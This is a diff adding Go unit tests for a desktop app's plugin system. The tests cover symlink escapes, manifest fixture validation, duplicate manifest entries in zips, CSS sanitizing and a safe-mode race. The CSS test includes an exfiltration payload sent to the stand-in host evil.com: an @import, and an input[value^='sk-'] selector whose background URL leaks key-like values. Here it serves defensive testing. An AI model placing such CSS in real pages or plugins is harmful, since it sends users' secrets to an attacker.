@@ -3,11 +3,15 @@ package plugins
 import (
 	"archive/zip"
 	"bytes"
+	"context"
 	"encoding/json"
 	"errors"
 	"os"
 	"path/filepath"
+	"sync"
 	"testing"
+
+	"github.com/Cookieboty/nomi-ai/apps/desktop-go/internal/repotest"
 )
 
 func buildTestZip(t *testing.T, entries map[string]string) []byte {
@@ -269,4 +273,132 @@ func TestBotAndConnectorContribAssets(t *testing.T) {
 			t.Fatalf("expected resolveSafeAssetFile to reject symlink escaping pluginDir")
 		}
 	}
+
+	// resolveSafeAssetDir must block symlink directory escapes for skills/characters.
+	skillEscape := filepath.Join(pluginDir, "skills-escape")
+	if err := os.Symlink(outsideDir, skillEscape); err == nil {
+		if _, ok := resolveSafeAssetDir(pluginDir, "skills-escape"); ok {
+			t.Fatalf("expected resolveSafeAssetDir to reject symlink escaping pluginDir")
+		}
+	}
+}
+
+func TestSharedManifestValidationFixtureConsistency(t *testing.T) {
+	raw, err := os.ReadFile(repotest.RepoPath("packages", "plugin-sdk", "tests", "fixtures", "manifest-cases.json"))
+	if err != nil {
+		t.Fatalf("read shared fixture: %v", err)
+	}
+	var fixture struct {
+		IDCases []struct {
+			ID    string `json:"id"`
+			Valid bool   `json:"valid"`
+		} `json:"idCases"`
+		TierCases []struct {
+			Name     string   `json:"name"`
+			Manifest Manifest `json:"manifest"`
+			Tier     string   `json:"tier"`
+		} `json:"tierCases"`
+	}
+	if err := json.Unmarshal(raw, &fixture); err != nil {
+		t.Fatalf("parse fixture: %v", err)
+	}
+	for _, tc := range fixture.IDCases {
+		m := Manifest{
+			SchemaVersion: 1,
+			ID:            tc.ID,
+			Version:       "1.0.0",
+			Name:          map[string]string{"en": "Test"},
+		}
+		err := ValidateManifest(&m)
+		if (err == nil) != tc.Valid {
+			t.Errorf("id=%q: valid=%v, want %v (err=%v)", tc.ID, err == nil, tc.Valid, err)
+		}
+	}
+	for _, tc := range fixture.TierCases {
+		got := ComputeTrustTier(tc.Manifest)
+		if got != tc.Tier {
+			t.Errorf("tier case %s: got %q, want %q", tc.Name, got, tc.Tier)
+		}
+	}
+}
+
+func TestZipRejectsDuplicateManifestVariants(t *testing.T) {
+	svc := New(t.TempDir(), nil)
+	var buf bytes.Buffer
+	zw := zip.NewWriter(&buf)
+	for _, entry := range []struct{ name, body string }{
+		{"manifest.json", `{"schemaVersion":1,"id":"dup.one","version":"1.0.0","name":{"en":"One"}}`},
+		{"./manifest.json", `{"schemaVersion":1,"id":"dup.two","version":"1.0.0","name":{"en":"Two"}}`},
+	} {
+		w, err := zw.Create(entry.name)
+		if err != nil {
+			t.Fatal(err)
+		}
+		if _, err := w.Write([]byte(entry.body)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := zw.Close(); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := svc.InstallData(buf.Bytes()); !errors.Is(err, ErrInvalid) {
+		t.Fatalf("expected ErrInvalid on duplicate manifest entries, got %v", err)
+	}
+}
+
+func TestSanitizePluginCSSStripsImportsAndExternalURLs(t *testing.T) {
+	raw := `@import url("https://evil.com/x.css");
+input[value^="sk-"]{ background: url("https://evil.com/leak"); }
+.ok { background: url("plugin://demo.pack/bg.png"); color: red; }`
+	cleaned := SanitizePluginCSS(raw)
+	if bytes.Contains([]byte(cleaned), []byte("@import")) {
+		t.Fatalf("expected @import stripped: %s", cleaned)
+	}
+	if bytes.Contains([]byte(cleaned), []byte("evil.com")) {
+		t.Fatalf("expected external url stripped: %s", cleaned)
+	}
+	if !bytes.Contains([]byte(cleaned), []byte("plugin://demo.pack/bg.png")) {
+		t.Fatalf("expected plugin:// url preserved: %s", cleaned)
+	}
+}
+
+func TestConcurrentSyncAllAndSetSafeModeRace(t *testing.T) {
+	svc := New(t.TempDir(), nil)
+	var mu sync.Mutex
+	var lastCount int
+	svc.RegisterConsumer(ContributionConsumerFunc{
+		KindName: "race.consumer",
+		Fn: func(_ context.Context, active []InstalledPlugin, scope *PluginScope) error {
+			mu.Lock()
+			lastCount = len(active)
+			mu.Unlock()
+			scope.OnDispose(func() {})
+			return nil
+		},
+	})
+	pkg := buildTestZip(t, map[string]string{
+		"manifest.json": `{"schemaVersion":1,"id":"race.safe","version":"1.0.0","name":{"en":"Race"}}`,
+	})
+	if _, err := svc.InstallData(pkg); err != nil {
+		t.Fatal(err)
+	}
+
+	var wg sync.WaitGroup
+	for i := 0; i < 8; i++ {
+		wg.Add(1)
+		go func(idx int) {
+			defer wg.Done()
+			svc.SetSafeMode(idx%2 == 0)
+			svc.SyncConsumers()
+		}(i)
+	}
+	wg.Wait()
+	svc.SetSafeMode(true)
+	mu.Lock()
+	got := lastCount
+	mu.Unlock()
+	if got != 0 {
+		t.Fatalf("expected 0 active plugins after final SafeMode=true, got %d", got)
+	}
+	svc.Dispose()
 }
